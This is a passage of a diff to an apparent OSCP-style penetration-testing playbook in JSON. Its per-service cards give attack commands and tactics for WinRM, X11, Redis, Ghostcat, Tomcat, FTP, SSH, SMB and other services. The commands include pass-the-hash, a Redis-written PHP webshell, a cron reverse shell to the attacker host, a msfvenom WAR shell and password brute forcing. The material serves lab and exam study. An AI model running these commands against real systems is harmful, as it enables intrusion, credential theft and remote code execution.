-    "objective": "Get an interactive Windows session with a credential or hash you already hold.",
-    "description": "WinRM is not really attacked, it is used. If an account is in Remote Management Users or is a local administrator, evil-winrm turns a password or an NT hash into a working PowerShell session.",
-    "commands": [
-     {
-      "cmd": "nxc winrm $IP -u users.txt -p <PASS> --continue-on-success",
-      "explanation": "Test the whole user list before committing to a session. Pwn3d! marks the accounts that will actually log in"
-     },
-     {
-      "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
-      "explanation": "The session itself. This is a real PowerShell prompt, not a reverse shell, so it survives and scrolls properly"
-     },
-     {
-      "cmd": "evil-winrm -i $IP -u '<USER>' -H '<NTHASH>'",
-      "explanation": "Pass the hash. No cracking needed - the NT hash alone is enough for WinRM"
-     },
-     {
-      "cmd": "evil-winrm -i $IP -u <USER> -p <PASS> -s ./scripts/",
-      "explanation": "Mount a local script directory so you can load winPEAS or PowerView straight into memory"
-     }
-    ],
-    "expected": "nxc prints one line per account: [-] for a refusal, [+] for a valid login and [+] ... Pwn3d! for one that can execute. evil-winrm prints an Evil-WinRM shell banner then a PS prompt. A refusal prints an WinRMAuthorizationError 401.",
-    "interpretation": "The important distinction is between a valid credential and a usable one. nxc shows both: a bare [+] means the password is correct but the account is not permitted to use WinRM, which is still a real finding and still worth carrying to the rest of the set, while Pwn3d! means you have a shell waiting. Prefer this over a reverse shell whenever it is available - the session is stable, it handles output properly, it uploads and downloads with a built-in command, and the -s flag loads PowerShell tooling into memory without ever writing it to disk, which sidesteps most of the antivirus friction. Pass the hash works here without any special flag, so an NT hash from a dumped SAM or from secretsdump goes straight in with -H and does not need cracking first. If 5985 is open and nothing you hold is accepted, that is a clear signal to go back for a credential rather than to attack the service, because WinRM itself has nothing to exploit. Give -H the NT half only. Unlike the impacket tools, evil-winrm does not want the LM:NT pair, and pasting the full pair is a silent failure. If 5985 refuses the connection, try 5986 with -S before deciding the credential is bad.",
-    "alternatives": [
-     {
-      "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>' -S",
-      "explanation": "SSL on 5986. If 5985 refuses the connection outright, try this before concluding the credential is wrong"
-     },
-     {
-      "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>' -c cert.pem -k key.pem -S",
-      "explanation": "Certificate authentication, for a host that will not take a password over WinRM"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
-  ],
-  "priority": 26
+  ]
  },
  {
   "id": "v6-svc-x11",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "env": "kali",
   "kind": "check",
   "title": "X11 enumeration (6000-6010)",
@@ -4585,57 +3751,18 @@
   "links": [],
   "tools": [],
   "install": "xspy is not packaged on this Kali; xwd, convert and xdotool are installed and cover screenshot and window enumeration.",
-  "attack": [
+  "priority": 19,
+  "seeAlso": [
    {
+    "id": "v6-exp-x11",
     "title": "X11 exploitation - keystrokes and screenshots from an open display (6000-6010)",
-    "objective": "Turn an unauthenticated X display into what the logged-in user is seeing and typing.",
-    "description": "An X server with access control disabled lets any host on the network read its screen and inject input. On a box where someone is logged in, that is a credential capture.",
-    "commands": [
-     {
-      "cmd": "xdpyinfo -display $IP:0",
-      "explanation": "Confirm the display accepts you. No authorisation protocol specified means access control is off"
-     },
-     {
-      "cmd": "xwd -root -display $IP:0 -out /tmp/x11.xwd && convert /tmp/x11.xwd /tmp/x11.png",
-      "explanation": "Screenshot the whole desktop. Open the png and read what is on screen"
-     },
-     {
-      "cmd": "xdotool -display $IP:0 key --window root ctrl+alt+t",
-      "explanation": "Inject input. A terminal you open on their desktop is a shell, though a very visible one"
-     },
-     {
-      "cmd": "xwininfo -root -tree -display $IP:0",
-      "explanation": "List every window with its title - often enough on its own to name the application holding the credential"
-     }
-    ],
-    "expected": "xdpyinfo prints a long display capability dump on success, or No protocol specified / cannot open display on failure. xwd writes a file you convert and view. xwininfo prints an indented window tree with titles.",
-    "interpretation": "The screenshot is the fastest payoff and the one to take first - a terminal, a password manager or a logged-in application visible on screen frequently resolves the box without any further work. Reading keystrokes is the stronger attack but needs a key logger rather than xdotool, and xspy is not installed here, so plan on the screenshot and the window tree as your realistic routes. Input injection works but is loud in a way that matters even in a lab: you are typing on somebody else’s visible desktop, and on the exam the box may be scripted to react. Use it only when you have a specific thing to type. If xdpyinfo is refused, access control is on and there is nothing further here without a cookie from the filesystem - note it and move on rather than grinding.",
-    "install": "xdotool, xwd and xwininfo are present. xspy for keystroke capture is not installed and has no Kali package.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
-  ],
-  "priority": 19
+  ]
  },
  {
   "id": "v3-sa-14",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "Redis / Memcached / unusual services",
   "description": "Uncommon services are often the intended attack vector. Redis without auth = file write = webshell or SSH key. Always research any unfamiliar port.",
   "commands": [
@@ -4719,70 +3846,18 @@
   "ports": [
    "6379"
   ],
-  "attack": [
+  "priority": 24,
+  "seeAlso": [
    {
+    "id": "v6-exp-redis",
     "title": "Redis exploitation - writing a key into a file that runs (6379)",
-    "objective": "Turn an unauthenticated Redis into a file write, and that write into an SSH key or a webshell.",
-    "description": "Redis saves its database to a path you control. Set the path to a directory that matters, set a key to your payload, and the save writes your content to disk as the redis user.",
-    "commands": [
-     {
-      "cmd": "redis-cli -h $IP info server",
-      "explanation": "Confirm no authentication and read the version and config file path. NOAUTH means you need a password first"
-     },
-     {
-      "cmd": "redis-cli -h $IP config get dir",
-      "explanation": "Where saves currently land, and whether you are allowed to change it. A refusal ends the write route here"
-     },
-     {
-      "cmd": "redis-cli -h $IP config set dir /var/www/html && redis-cli -h $IP config set dbfilename s.php && redis-cli -h $IP set x '<?php system($_GET[0]); ?>' && redis-cli -h $IP save",
-      "explanation": "The webshell write in full. Point dir at the webroot you found during web enumeration"
-     },
-     {
-      "cmd": "redis-cli -h $IP config set dir /var/lib/redis/.ssh",
-      "explanation": "The other target: write authorized_keys instead when the redis user has a usable home and SSH is open"
-     }
-    ],
-    "expected": "info server prints a block of version and path fields, or NOAUTH Authentication required. config get dir prints the current directory or an error when config is renamed. Each config set and the final save print OK.",
-    "interpretation": "This is a file write dressed up as a database, so the only real question is where to point it. The webroot is the first choice when a web service is open, because a shell there executes immediately and needs nothing else. The redis user home with an authorized_keys file is the second, and it only pays when SSH is also open and that user has a shell. The RDB file gets a short binary header and footer around your content, which breaks nothing for PHP and nothing for authorized_keys as long as you pad your key with newlines either side. A renamed or disabled CONFIG command ends the write route cleanly - do not grind on it. Fall back to reading the keyspace, because session tokens and cached credentials in Redis have carried boxes on their own. Memcached on 11211 is the same idea with less reach: you can read cached objects, but there is no equivalent write to disk.",
-    "alternatives": [
-     {
-      "cmd": "redis-cli -h $IP config set dir /var/spool/cron && redis-cli -h $IP config set dbfilename root && redis-cli -h $IP set x '\\n* * * * * bash -i >& /dev/tcp/<KALI_IP>/4444 0>&1\\n' && redis-cli -h $IP save",
-      "explanation": "Cron write when there is no webroot and no SSH. Needs the redis user to be root, which is common"
-     },
-     {
-      "cmd": "redis-cli -h $IP slaveof <KALI_IP> 6379",
-      "explanation": "Replication attack: serve a rogue master, then MODULE LOAD the .so it replicates. Works when every file-write target is unwritable"
-     },
-     {
-      "cmd": "redis-cli -h $IP --scan --pattern '*'",
-      "explanation": "Read the keyspace before writing anything - session tokens and cached credentials have carried boxes on their own"
-     }
-    ],
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
+    "why": "what to do with this service once you know what it is"
    }
-  ],
-  "priority": 24
+  ]
  },
  {
   "id": "v6-svc-ajp",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "env": "kali",
   "kind": "check",
   "title": "AJP / Ghostcat enumeration (8009)",
@@ -4843,60 +3918,19 @@
     "id": "v3-web-17",
     "title": "Tomcat manager exploitation",
     "why": "where a credential recovered from web.xml is spent"
+   },
+   {
+    "id": "v6-exp-ajp",
+    "title": "AJP / Ghostcat exploitation - reading Tomcat files through 8009",
+    "why": "what to do with this service once you know what it is"
    }
   ],
   "install": "The nmap script http-vuln-cve2020-1938 is not shipped on this Kali — use searchsploit to find a standalone Ghostcat exploit instead.",
-  "attack": [
-   {
-    "title": "AJP / Ghostcat exploitation - reading Tomcat files through 8009",
-    "objective": "Read files out of the Tomcat web application directory through the AJP connector, without any credential.",
-    "description": "Ghostcat, CVE-2020-1938, lets anyone who can reach the AJP port read any file under the web application root. WEB-INF/web.xml is the usual target because it names everything else.",
-    "commands": [
-     {
-      "cmd": "searchsploit -m 48143",
-      "explanation": "The Ghostcat read exploit. searchsploit -x 48143 first if you want to read it before running it"
-     },
-     {
-      "cmd": "python3 48143.py -p 8009 -f WEB-INF/web.xml $IP",
-      "explanation": "Read the application descriptor. It names the servlets, the paths and frequently a credential"
-     },
-     {
-      "cmd": "python3 48143.py -p 8009 -f WEB-INF/classes/application.properties $IP",
-      "explanation": "Where database and manager credentials actually live once web.xml points you at them"
-     },
-     {
-      "cmd": "nmap -Pn -sV -p 8009 $IP",
-      "explanation": "Confirm the version first - the fix landed in 9.0.31, 8.5.51 and 7.0.100"
-     }
-    ],
-    "expected": "searchsploit -m copies the script into the current directory. A successful read prints the file contents as XML or key-value text. A patched or wrong path prints an empty response or a connection error. nmap prints the AJP13 service and the Tomcat version.",
-    "interpretation": "This is a file read, not code execution, and the distinction matters for how you spend the next twenty minutes. The exploit as published will also attempt an upload-and-include path to execution, but that needs a file you have already managed to upload somewhere under the application root, which is a separate problem you usually have not solved. So treat the read as the goal and aim it well. WEB-INF/web.xml first, because it is always present and it names the rest of the application; then whatever properties or configuration files it points at, which is where the database password and the Tomcat manager credentials turn up. A manager credential read this way hands you straight to the WAR deployment card, and that pairing - Ghostcat for the credential, manager for the shell - is the intended route on more than one lab box. Check the version before committing. The patch is in 9.0.31, 8.5.51 and 7.0.100, and against a patched connector this costs you time and returns nothing.",
-    "install": "No NSE script for CVE-2020-1938 ships with this nmap. The exploit-db module 48143 is the practical route and searchsploit is installed.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
-   }
-  ],
   "priority": 31
  },
  {
   "id": "v3-sa-14g",
-  "phase": "Standalone: Services",
+  "phase": "Standalone: Service Enumeration",
   "title": "Tomcat manager (8080, 8443)",
   "description": "Apache Tomcat with accessible manager app = instant shell via WAR file deploy. Default creds are extremely common.",
   "commands": [
@@ -4984,54 +4018,1632 @@
   "conditional": {
    "when": "an HTTP service on this host identifies as Apache Tomcat, on any port"
   },
-  "attack": [
-   {
-    "title": "Tomcat exploitation - manager to WAR to shell (8080, 8443)",
-    "objective": "Turn access to the Tomcat manager application into a shell by deploying a WAR you built.",
-    "description": "Tomcat ships with default credentials often enough that the manager application is a standard OSCP foothold. Once you can reach it, deploying a WAR is code execution by design.",
-    "commands": [
-     {
-      "cmd": "curl -s -u <USER>:<PASS> http://$IP:8080/manager/text/list",
-      "explanation": "Confirm the credential and see what is deployed. tomcat/tomcat, tomcat/s3cret and admin/admin are the usual pairs"
-     },
-     {
-      "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=<KALI_IP> LPORT=<PORT> -f war -o rev.war",
-      "explanation": "Build the WAR. The jsp payload runs inside Tomcat itself and needs nothing installed on the target"
-     },
-     {
-      "cmd": "curl -s -u <USER>:<PASS> --upload-file rev.war \"http://$IP:8080/manager/text/deploy?path=/rev\"",
-      "explanation": "Deploy it. Start your listener before the next step, not after"
-     },
-     {
-      "cmd": "curl -s http://$IP:8080/rev/",
-      "explanation": "Trigger it. The request hangs while your listener catches the shell"
-     }
-    ],
-    "expected": "The list call prints OK followed by a line per application, or a 403 with an access denied page. msfvenom prints the payload size and writes rev.war. The deploy prints OK - Deployed application. The trigger request hangs and your listener prints a connection.",
-    "interpretation": "Check which manager you can reach before you plan: /manager/html is the interface, /manager/text is the scriptable one the commands above use, and /host-manager is a different application with different credentials. A 403 rather than a 401 usually means the manager is restricted by address, which is worth noting as something a pivot might solve later. Default credentials carry this far more often than any exploit. Work through the standard pairs by hand before reaching for a brute force, and check tomcat-users.xml if any file read is available to you anywhere else on the box - it holds the passwords in cleartext. Undeploy your WAR when you are done. It is good practice, it keeps the box usable for the next thing you try, and on the exam it keeps your own report accurate. If the manager is unreachable, this card is finished but Tomcat is not - check the version for the path traversal and deserialisation CVEs, and check AJP on 8009 separately.",
-    "decision": [
-     {
-      "set": "done_find",
-      "when": "You got code execution, a file read or a credential out of the service"
-     },
-     {
-      "set": "done_none",
-      "when": "Every route here was tried and the service gives nothing"
-     },
-     {
-      "set": "working",
-      "when": "A route is open and you are still working it"
-     },
-     {
-      "set": "blocked",
-      "when": "The route exists but you are missing the credential or access it needs"
-     }
-    ]
-   }
-  ],
   "ports": [
    "8080",
    "8443"
+  ],
+  "priority": 30,
+  "seeAlso": [
+   {
+    "id": "v6-exp-tomcat",
+    "title": "Tomcat exploitation - manager to WAR to shell (8080, 8443)",
+    "why": "what to do with this service once you know what it is"
+   }
+  ]
+ },
+ {
+  "id": "v6-exp-ftp",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "FTP exploitation - anonymous write and credential reuse (21)",
+  "objective": "Find out whether this FTP root is somewhere that executes, and whether its credentials open anything else.",
+  "description": "FTP on its own is rarely the foothold. FTP whose directory is also a webroot very often is, and that single overlap is worth checking before anything else on the service.",
+  "ports": [
+   "21"
+  ],
+  "commands": [
+   {
+    "cmd": "ftp -n $IP <<< $'user anonymous anonymous\\nbinary\\nput shell.php\\nls\\nquit'",
+    "explanation": "Test anonymous write. If the put succeeds the next question is only whether anything serves that directory"
+   },
+   {
+    "cmd": "curl http://$IP/shell.php",
+    "explanation": "The check that matters: is the FTP root the webroot. Try the filename at every web port and vhost you found"
+   },
+   {
+    "cmd": "wget -m --no-passive ftp://anonymous:anonymous@$IP",
+    "explanation": "Mirror the whole tree when write is refused. Read is still worth having - config files and backups live here"
+   },
+   {
+    "cmd": "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt -f ftp://$IP",
+    "explanation": "Only once enumeration gave you real usernames. -f stops at the first hit"
+   }
+  ],
+  "expected": "The put prints a 226 Transfer complete, or 550 Permission denied. curl returns the file contents, your shell executing, or a 404. wget writes a directory tree under $IP. hydra prints a host login password line per valid pair.",
+  "interpretation": "The whole value of anonymous FTP write is whether another service reads the same directory. Upload a harmless marker first and go looking for it over HTTP on every port and vhost you found - if it comes back, replace it with a webshell and you have the box. If nothing serves it, write access is still worth noting but is not a foothold on its own. Read-only anonymous access is worth a full mirror every time, because the payoff is a credential in a config file, a backup archive or a script, not the files themselves. Version matters here more than on most services: vsftpd 2.3.4 and ProFTPD 1.3.3c carry backdoors that searchsploit will name outright, so check the banner you captured during enumeration before you spend time on anything else. Brute forcing FTP is a last resort and only against usernames you actually enumerated - a blind run against rockyou is an hour you will not get back on the exam. Check anonymous access on every port the scan identified as FTP, not just 21 - putting it on an unusual high port is a standard lab trick, and the whole box can turn on a service you skipped because of its port number. If a listing hangs rather than refusing, switch to passive mode before concluding anything.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "21 open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-6",
+    "title": "FTP enumeration (21)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nmap -Pn --script ftp-anon -p '<ALL_FTP_PORTS>' $IP",
+    "explanation": "Anonymous FTP is not only on 21 - lab boxes have shipped it on high ports, so test every port the scan called ftp"
+   },
+   {
+    "cmd": "ftp -n $IP <<< $'user anonymous anonymous\\npassive\\nls\\nquit'",
+    "explanation": "Retry in passive mode. A listing that hangs in active mode is a firewall, not an empty directory"
+   }
+  ],
+  "priority": 6
+ },
+ {
+  "id": "v6-exp-ssh",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "SSH exploitation - key reuse, found keys and targeted spraying (22)",
+  "objective": "Get a shell over SSH using a key or password you found elsewhere, rather than by attacking the daemon.",
+  "description": "The SSH daemon itself is almost never the vulnerability. What gets you in is a private key from a readable share, a password reused from another service, or a username that takes its own name as a password.",
+  "ports": [
+   "22"
+  ],
+  "commands": [
+   {
+    "cmd": "chmod 600 ./found_key && ssh -i ./found_key <USER>@$IP",
+    "explanation": "Any private key you recovered from a share, a web directory or a database. SSH refuses a key with loose permissions"
+   },
+   {
+    "cmd": "ssh-keygen -y -f ./found_key",
+    "explanation": "Prints the public key, which names the user the key belongs to when the comment survived"
+   },
+   {
+    "cmd": "nxc ssh $IP -u users.txt -p passwords.txt --continue-on-success",
+    "explanation": "Spray credentials you already hold across the user list. Not a wordlist run - a reuse test"
+   },
+   {
+    "cmd": "hydra -l <USER> -P /usr/share/wordlists/rockyou.txt -t 4 -f ssh://$IP",
+    "explanation": "Last resort, one real username, -t 4 because SSH throttles and a higher rate just produces false negatives"
+   }
+  ],
+  "expected": "A successful key login prints the motd and a shell prompt. A rejected key prints Permission denied (publickey). An encrypted key prompts Enter passphrase. nxc prints [+] per working pair. hydra prints a host login password line on success.",
+  "interpretation": "Spend your time finding the credential, not attacking the service. Every SSH foothold on the exam comes from somewhere else on the box: a key in a readable NFS or SMB share, a key in a backup archive, a password in a database or a config file, or a password already working on another service. An encrypted private key is not a dead end - ssh2john and then john against rockyou cracks lab passphrases quickly, and that is a far better use of an hour than brute forcing the daemon. Check the key permissions before you conclude a key does not work: SSH silently refuses anything more open than 600, and that error looks identical to a wrong key. Brute forcing SSH is the single biggest time sink on the exam. Run it only against a username you actually enumerated, keep the thread count low, and let it run in the background while you work something else rather than watching it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "22 open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-5",
+    "title": "SSH enumeration (22)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ssh -i ./found_key -o PubkeyAcceptedKeyTypes=+ssh-rsa -o HostKeyAlgorithms=+ssh-rsa '<USER>'@$IP",
+    "explanation": "An old RSA key against a current OpenSSH client is refused by policy, not by the server - this re-enables it"
+   },
+   {
+    "cmd": "ssh2john ./found_key > key.hash && john --wordlist=/usr/share/wordlists/rockyou.txt key.hash",
+    "explanation": "An encrypted key is not a dead end. Lab passphrases crack in minutes"
+   },
+   {
+    "cmd": "puttygen key.ppk -O private-openssh -o id_rsa",
+    "explanation": "A .ppk from a Windows box is not an OpenSSH key until you convert it"
+   }
+  ],
+  "priority": 27
+ },
+ {
+  "id": "v6-exp-mail",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "Mail exploitation - relay, mailbox access and the client-side handoff (25, 110, 143)",
+  "objective": "Decide whether this mail service gives you a mailbox, a relay you can phish through, or only a user list.",
+  "description": "Mail is rarely a direct foothold. It is a user list, a credential test and, when a client-side attack is in scope, the delivery mechanism for one.",
+  "ports": [
+   "25"
+  ],
+  "commands": [
+   {
+    "cmd": "nc -nv $IP 25",
+    "explanation": "Talk to the service by hand. VRFY, EXPN and RCPT TO are how you confirm which users exist"
+   },
+   {
+    "cmd": "swaks --to <USER>@<DOMAIN> --from admin@<DOMAIN> --server $IP --body \"<BODY>\"",
+    "explanation": "Test whether the server relays for you. A delivered message to an external address is an open relay"
+   },
+   {
+    "cmd": "curl -k --url imaps://$IP --user \"<USER>:<PASS>\" --request \"EXAMINE INBOX\"",
+    "explanation": "Cash in a credential you already hold. Mailboxes carry passwords for every other service"
+   },
+   {
+    "cmd": "nxc smtp $IP -u users.txt -p '<PASS>'",
+    "explanation": "Spray one known password across the user list rather than many passwords at one user"
+   }
+  ],
+  "expected": "The nc session prints a 220 banner and responds to each verb with a 250, 252 or 550 code. swaks prints the full SMTP conversation and whether the message was accepted. A successful curl prints the IMAP EXAMINE response with a message count; a failure prints AUTHENTICATIONFAILED.",
+  "interpretation": "Set your expectation correctly: on a standalone exam box mail is almost always a supporting service, and the thing you take from it is a confirmed list of usernames for use elsewhere. VRFY is frequently disabled, so fall back to RCPT TO, which leaks the same information through the acceptance code. An open relay only matters when the box is clearly built around a client-side attack - a user who reads mail, a document handling workflow - and in that case this card hands off to the client-side attack material rather than resolving here. A mailbox you can actually open is the real prize and is worth reading in full, because password reset mail, onboarding mail and automated notifications routinely contain credentials in cleartext. Treat POP3 and IMAP as credential checks first: if a password you already hold is accepted here, it is reused, and that is a stronger signal than anything in the mailbox.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "25, 110 or 143 open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-9",
+    "title": "SMTP enumeration (25)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "install": "swaks is not installed by default on this box - sudo apt install swaks, or test relay by hand through nc.",
+  "priority": 16
+ },
+ {
+  "id": "v6-exp-tftp",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "TFTP exploitation - blind writes into a served directory (69 UDP)",
+  "objective": "Find out whether this TFTP server will take a file, and whether anything else on the box serves the directory it lands in.",
+  "description": "TFTP has no authentication and no directory listing, so it is worked blind: you can only confirm a write by reading the file back or by finding it through another service.",
+  "ports": [
+   "69"
+  ],
+  "commands": [
+   {
+    "cmd": "tftp $IP -c put /etc/hostname test.txt",
+    "explanation": "Test write with something harmless. No output at all is what success looks like here"
+   },
+   {
+    "cmd": "tftp $IP -c get test.txt /tmp/tftp-readback",
+    "explanation": "Read it back. This is the only confirmation TFTP gives you that the write landed"
+   },
+   {
+    "cmd": "tftp $IP -c put shell.php shell.php",
+    "explanation": "The payload, once a write is confirmed and you know where the root is"
+   },
+   {
+    "cmd": "nmap -sU -p 69 --script tftp-enum $IP",
+    "explanation": "Guess common filenames when write is refused - router and switch configs are the usual prize"
+   }
+  ],
+  "expected": "tftp prints nothing on a successful put or get and returns to the prompt. A failure prints Error code 2: Access violation or times out. The readback file appears in /tmp. tftp-enum prints each filename it found.",
+  "interpretation": "Everything here depends on locating the TFTP root, because a write you cannot reach is not a foothold. On Windows it is often a tool-specific directory such as a SolarWinds or PXE folder, on Linux usually /srv/tftp or /var/lib/tftpboot - and the one case that pays immediately is when it overlaps a webroot, so try the filename over HTTP as soon as a put succeeds. The silence is the hardest part of the service: no listing, no confirmation, no error you can trust, so always put a harmless marker and get it back before you conclude anything. Read-only TFTP is still worth ten minutes with tftp-enum, because network device configs stored here carry hashed or even cleartext credentials that are then reused elsewhere in the set. Remember it is UDP: an open|filtered result from the scan is not a negative, and this is one of the services worth testing anyway.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "69/UDP open or open|filtered on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-svc-tftp",
+    "title": "TFTP enumeration (69 UDP)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "for f in config.txt startup-config running-config system.cfg backup.cfg; do tftp $IP -c get $f /tmp/tftp-$f; done",
+    "explanation": "The filenames worth guessing blind. Network device configs carry credentials that are reused elsewhere"
+   }
+  ],
+  "priority": 12
+ },
+ {
+  "id": "v6-exp-runix",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "r-services exploitation - trust relationships without a password (512-514)",
+  "objective": "Find out whether this host trusts a username or a machine enough to let you in with no password at all.",
+  "description": "rlogin, rsh and rexec authenticate on trust rather than a password. A .rhosts or hosts.equiv entry means the right username from the right host simply gets a shell.",
+  "ports": [
+   "79",
+   "512",
+   "513",
+   "514"
+  ],
+  "commands": [
+   {
+    "cmd": "rlogin -l root $IP",
+    "explanation": "The direct attempt. Try root first, then every username enumeration produced"
+   },
+   {
+    "cmd": "rsh $IP -l <USER> id",
+    "explanation": "Run a single command instead of taking a session - faster for testing a list of usernames"
+   },
+   {
+    "cmd": "finger <USER>@$IP",
+    "explanation": "Confirm which accounts exist and which are logged in, before spending attempts on names that do not"
+   },
+   {
+    "cmd": "nmap -Pn --script rlogin-brute,rexec-brute -p 512,513 $IP",
+    "explanation": "Only when trust is refused and enumeration gave you real usernames"
+   }
+  ],
+  "expected": "A trusted rlogin drops straight to a shell prompt with no password. An untrusted one prints Password: or permission denied. rsh prints the command output or poll: protocol failure in circuit setup. finger prints a Login Name TTY Idle table, or nothing for an unknown user.",
+  "interpretation": "The presence of r-services on a modern lab box is a deliberate signpost rather than an accident - they are forty years obsolete, so if they are running they are almost certainly the intended route. Work them before anything slower. Trust is per username, so a refusal for root says nothing about the other accounts; run through every name enumeration gave you, and remember that a wildcard .rhosts accepts any username from any host. finger is the natural partner here because it names the accounts worth trying and shows who is currently logged in, which is the same information the trust is usually built around. Brute forcing is the fallback and a poor one - these daemons are slow and often drop connections, so a short list of real usernames with a short list of likely passwords is the only version of it worth running on the exam.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service"
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it"
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs"
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "512, 513 or 514 open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-svc-runix",
+    "title": "Legacy UNIX services — finger, rexec, rlogin, rsh (79, 512-514)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "priority": 18
+ },
+ {
+  "id": "v6-exp-smb",
+  "phase": "Standalone: Service Exploitation",
+  "kind": "check",
+  "env": "kali",
+  "title": "SMB exploitation - shares, exec and EternalBlue (139, 445)",
+  "objective": "Turn SMB access into files you can read, files you can plant, or a shell - in that order of likelihood.",
+  "description": "SMB is the single most productive non-web service on OSCP. Three separate routes live here: reading what anonymous access already gives you, writing somewhere that something else executes, and running code directly with a credential.",
+  "ports": [
+   "139",
+   "445"
+  ],
+  "commands": [
+   {
+    "cmd": "smbclient -N //$IP/'<SHARE>' -c 'recurse ON; prompt OFF; mget *'",
+    "explanation": "Pull an anonymous share down whole. Scripts, backups and config files on a share are where credentials come from"
+   },
+   {
+    "cmd": "nxc smb $IP -u <USER> -p <PASS> -x whoami",
+    "explanation": "Command execution with a credential. Drop -x and add --shares or --sam to see what the account reaches first"
+   },
+   {
+    "cmd": "impacket-psexec <DOMAIN>/<USER>:<PASS>@$IP",
+    "explanation": "A SYSTEM shell when the account is a local admin. Try impacket-wmiexec instead if psexec is caught or the share write fails"
+   },
+   {
+    "cmd": "nmap -Pn --script smb-vuln-ms17-010 -p 445 $IP",
+    "explanation": "Confirm EternalBlue before spending time on it. Only worth running against unpatched Windows 7 and 2008 era hosts"
+   }
+  ],
+  "expected": "The smbclient pull prints getting file lines, or NT_STATUS_ACCESS_DENIED. nxc prints Pwn3d! next to the host when the account can execute, and otherwise just [+] for a valid login. psexec prints a service upload then a shell as nt authority\\system. The nmap script prints State: VULNERABLE or nothing at all.",
